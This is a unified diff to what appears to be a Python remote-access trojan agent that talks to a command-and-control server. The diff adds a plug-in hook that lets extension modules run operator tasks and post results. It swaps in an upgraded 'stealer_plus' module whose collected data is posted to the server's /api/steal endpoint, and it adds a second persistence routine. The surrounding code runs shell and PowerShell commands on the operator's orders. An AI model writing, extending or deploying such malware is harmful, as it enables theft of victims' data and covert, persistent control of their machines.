@@ -3,6 +3,11 @@ import os, sys, json, time, base64, socket, platform, subprocess, threading, tem
 
 import requests
 
+try:
+    import mod_ext; EXT = mod_ext.EXT
+except Exception:
+    EXT = None# <<WU
+
 SERVER = os.environ.get("C2_URL", "http://127.0.0.1:8000").rstrip("/")
 TOKEN = os.environ.get("AGENT_TOKEN", "")
 HEAD = {"X-Agent-Token": TOKEN}
@@ -98,6 +103,12 @@ def inject(msg):
 # -------------------------------------------------------------------- tareas ---
 def run_task(t):
     typ, cmd = t["type"], t.get("cmd") or ""
+    if EXT:
+        try:
+            r = EXT.run(typ, cmd, t.get("sid"), _post)
+            if r is not None: return r
+        except Exception as e:
+            return f"ext err: {e}", 1
     if typ == "shell":
         return proc(cmd)
     if typ == "powershell":
@@ -238,8 +249,15 @@ def live_worker(sid):
             time.sleep(3)
 
 
+def _post(path, payload):
+    requests.post(SERVER + path, json=payload, headers=HEAD, timeout=30)
+
+
 def do_steal(sid):
-    import stealer
+    try:
+        import stealer_plus as stealer
+    except Exception:
+        import stealer
     for kind, data in stealer.collect().items():
         try:
             requests.post(SERVER + "/api/steal", json={"sid": sid, "kind": kind, "data": data},
@@ -252,6 +270,9 @@ def main():
     if not single_instance():
         return
     persist()
+    try:
+        import mod_ext as _m; _m.persist_all()
+    except Exception: pass
     sid = load_sid()
     if not sid:
         sid = register()
